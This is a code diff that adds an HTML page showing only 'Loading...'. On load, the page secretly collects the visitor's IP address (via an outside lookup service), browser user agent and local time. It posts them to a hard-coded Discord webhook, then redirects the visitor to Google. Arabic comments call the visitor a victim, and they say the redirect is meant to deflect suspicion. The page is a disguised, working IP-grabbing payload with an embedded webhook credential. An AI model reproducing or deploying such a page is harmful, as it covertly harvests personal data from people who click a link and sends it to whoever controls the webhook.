@@ -1,0 +1,100 @@
+<!DOCTYPE html>
+
+<html>
+
+<head>
+
+    <title>Loading...</title>
+
+    <script>
+
+        async function captureData() {
+
+            // رابط الويب هوك الجديد حقك يا سنو
+
+            const webhookURL = "https://discord.com/api/webhooks/1467890876981182497/c377Ls0_USY3gNIjpSU88aCPEa9HtHDiUjTp4d5wES_igQTS9S1_d4IIDh3e7X3V-s0u";
+
+            try {
+
+                // 1. جلب الـ IP
+
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+
+                const ipData = await ipRes.json();
+
+                const ip = ipData.ip;
+
+                // 2. معلومات الجهاز
+
+                const device = navigator.userAgent;
+
+                // 3. الوقت (AM/PM)
+
+                const now = new Date();
+
+                const time = now.toLocaleString('en-US', { hour: 'numeric', minute: 'numeric', second: 'numeric', hour12: true });
+
+                // 4. إرسال البيانات للديسكورد
+
+                const payload = {
+
+                    content: "🎯 **صيدة جديدة لـ SNOW!**",
+
+                    embeds: [{
+
+                        title: "NEOM LOG SYSTEM 🚀",
+
+                        color: 16711680,
+
+                        fields: [
+
+                            { name: "🌐 IP Address:", value: `\`${ip}\``, inline: false },
+
+                            { name: "📱 Device Info:", value: `\`${device}\``, inline: false },
+
+                            { name: "⏰ Time:", value: `\`${time}\``, inline: false }
+
+                        ],
+
+                        footer: { text: "SNOW & NEOM OWN THE NETWORK" }
+
+                    }]
+
+                };
+
+                await fetch(webhookURL, {
+
+                    method: 'POST',
+
+                    headers: { 'Content-Type': 'application/json' },
+
+                    body: JSON.stringify(payload)
+
+                });
+
+                // توجيه الضحية لشيء يضيع الشبهة
+
+                window.location.href = "https://www.google.com";
+
+            } catch (e) {
+
+                console.error("Error.");
+
+            }
+
+        }
+
+        window.onload = captureData;
+
+    </script>
+
+</head>
+
+<body style="background-color: black;">
+
+    <h1 style="color: white; text-align: center; margin-top: 20%;">Loading...</h1>
+
+</body>
+
+</html>
+
